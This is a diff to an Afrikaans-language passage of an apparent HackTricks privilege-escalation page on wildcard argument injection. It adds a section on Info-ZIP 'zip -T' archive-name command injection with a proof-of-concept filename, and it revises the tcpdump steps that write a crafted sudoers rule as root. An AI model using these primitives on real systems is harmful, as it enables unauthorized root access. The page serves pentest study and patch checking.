@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Wildekaart- (ook bekend as *glob*-) **argumentinspuiting** vind plaas wanneer ’n bevoorregte skrip ’n Unix-binêre lêer soos `tar`, `chown`, `rsync`, `zip`, `7z`, … met ’n ongekwoteerde wildekaart soos `*` uitvoer.  
-> Omdat die dop die wildekaart uitbrei **voordat** die binêre lêer uitgevoer word, kan ’n aanvaller wat lêers in die werkgids kan skep, lêername maak wat met `-` begin, sodat dit as **opsies in plaas van data** geïnterpreteer word, waardeur arbitrêre vlae of selfs opdragte effektief ingesmokkel word.<sup>[[6]](#references)</sup>
-> Hierdie bladsy versamel die nuttigste primitives, onlangse navorsing en moderne opsporingsmetodes vir 2023–2025.
+> Wildcard- (ook genoem *glob*-) **argumentinspuiting** vind plaas wanneer ’n bevoorregte skrip ’n Unix-binêre lêer soos `tar`, `chown`, `rsync`, `zip`, `7z`, … met ’n ongekwoteerde jokerteken soos `*` uitvoer.  
+> Omdat die dop die jokerteken uitbrei **voordat** die binêre lêer uitgevoer word, kan ’n aanvaller wat lêers in die werkdirectory kan skep, lêername saamstel wat met `-` begin, sodat hulle as **opsies in plaas van data** geïnterpreteer word, en sodoende arbitrêre vlae of selfs opdragte insmokkel.<sup>[[6]](#references)</sup>
+> Hierdie bladsy versamel nuttige primitiewe en onlangse navorsing tot en met 2026.
+
+Vir die opsporing van bevoorregte take, sien [cron en systemd-tydskakelaars](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). Vir rsync-blootstelling wat spesifiek op daemone van toepassing is, sien [penetrasietoetsing van rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ Dit werk steeds met `-- *`, omdat die 7-Zip-opdragreëlkoppelvlak uitdruklik bei
 
 ## zip
 
-Twee baie praktiese primitives bestaan wanneer ’n toepassing gebruikerbeheerde lêername aan `zip` deurgee (hetsy via ’n jokerteken, hetsy deur name op te som sonder `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Argiefnaam-inspuiting in Info-ZIP `zip -T`
+
+’n Afsonderlike sink bestaan wanneer ’n bevoorregte omhulsel **’n argief met ’n aanvallergekose naam toets** met `zip -T`, selfs al gee die omhulsel daardie naam as een aangehaalde argument deur en brei dit nooit `*` uit nie. Geaffekteerde Unix Info-ZIP-bouweergawes voeg die argiefpadnaam in by die opdrag wat gebruik word om die toetser aan te roep. Dopmeta-karakters in die argief se **lêernaam**, nie ’n argiefinskrywing of ’n ingevoegde `-TT`-opsie nie, kan dan kode uitvoer met die omhulsel se identiteit.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Kontroleer die geïnstalleerde pakket se pleisterstatus: Debian het dit in `zip` 3.0-16 reggestel, en verskafferterugporte kan ’n ander weergawe gebruik. Die macOS-`zip`-bouweergawe is nie deur die oorspronklike verslag geraak nie.<sup>[[19]](#references)[[21]](#references)</sup>
+
+In ’n weggooitoetsgids op ’n geaffekteerde bouweergawe skep hierdie onskadelike toets ’n argief waarvan die letterlike lêernaam dop-sintaksis bevat, en vra dan vir `zip -T` om dit te toets. Die merkerlêer wys dat die toetseropdrag deur ’n dop geïnterpreteer is; dit vereis **nie** beheer oor die argief se inhoud nie, buiten die skep van ’n geldige argief.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Lêername van lede wat soos opsies lyk
+
+Twee ander praktiese primitiewe bestaan wanneer ’n toepassing lêername wat deur die gebruiker beheer word aan `zip` deurgee (hetsy via ’n jokerteken of deur name op te som sonder `--`). Hiervoor moet die argumente wat as *lede* deurgegee word, beheer word, eerder as die argiefpadnaam.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE via toetskoppelhaak: `-T` aktiveer “argief toets” en `-TT <cmd>` vervang die toetser met ’n arbitrêre program (lang vorm: `--unzip-command <cmd>`). As jy lêername kan inspuit wat met `-` begin, verdeel die vlae oor afsonderlike lêername sodat die ontleding van kort opsies werk.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Skryf arbitrêre inhoud deur ’n vervaardigde PCAP met `-r` terug te speel (bv. om ’n sudoers-reël by te voeg).<sup>[[3]](#references)[[18]](#references)</sup>
+- PCAP-gestruktureerde skryf deur ’n vervaardigde opname via `-r` weer te speel. Die `-w`-uitvoer bevat binêre PCAP-opskrifte, dus is dit **nie** ’n algemene presiese grepe-arbitrêre skryfaksie nie. ’n Teksverbruiker soos sudoers kan steeds ’n latere loonvragreël aanvaar ondanks dat die opskrif as ongeldige sintaksis verwerp word; verifieer daardie verbruikergedrag voordat jy op die skryfaksie staatmaak.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Skep ’n PCAP wat die presiese ASCII-loonvrag bevat en skryf dit as root</summary>
+<summary>Speel ’n PCAP met ’n ingebedde sudoers-reël weer af</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp`-handleiding](https://man.openbsd.org/scp)
 - [18] [tcpdump(8)-handleiding](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP-toetsopsie-opdrag-inspuiting](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - bekendmaking van Info-ZIP-toetsopsie-opdrag-inspuiting](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - regstelling vir opdrag-inspuiting in Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
